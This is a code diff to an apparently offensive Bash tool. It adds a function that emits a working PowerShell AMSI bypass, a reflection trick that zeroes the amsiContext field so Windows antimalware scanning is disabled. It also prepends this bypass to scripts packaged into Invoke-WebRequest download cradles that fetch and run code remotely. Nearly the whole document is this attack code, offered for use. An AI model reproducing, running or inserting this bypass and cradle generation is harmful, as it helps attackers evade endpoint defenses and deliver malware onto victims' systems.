@@ -373,11 +373,26 @@ convert_to_cradle() {
         echo "Usage: convert_to_cradle <script>"
         return 1
     fi
-    local output_file="cradle_$RANDOM_cradle.txt"
+    local output_file="cradle_$(get_random).txt"
     if [[ ! -z $target_cradle_file ]]; then
         output_file="$target_cradle_file"
     fi
-    echo -n "$script" > "$output_file"
+    local amsi_bypass=$(get_amsi_bypass)
+    echo -n "$amsi_bypass" > "$output_file"
+    echo -n "$script" >> "$output_file"
     output_cmd=$(generate_iwr_cradle "$output_file")
     echo "$output_cmd"
+}
+
+get_amsi_bypass() {
+    echo "\$a=[Ref].Assembly.GetTypes();Foreach(\$b in \$a) {if (\$b.Name -like \"*iUtils\") {\$c=\$b}};\$d=\$c.GetFields('NonPublic,Static');Foreach(\$e in \$d) {if (\$e.Name -like \"*Context\") {\$f=\$e}};\$g=\$f.GetValue(\$null);[IntPtr]\$ptr=\$g;[Int32[]]\$buf = @(0);[System.Runtime.InteropServices.Marshal]::Copy(\$buf, 0, \$ptr, 1)" > bypass.txt
+    generate_iwr_cradle bypass.txt
+
+}
+
+get_random() {
+    if [[ ! -f random.txt ]]; then
+        echo $RANDOM > random.txt
+    fi
+    cat random.txt
 }
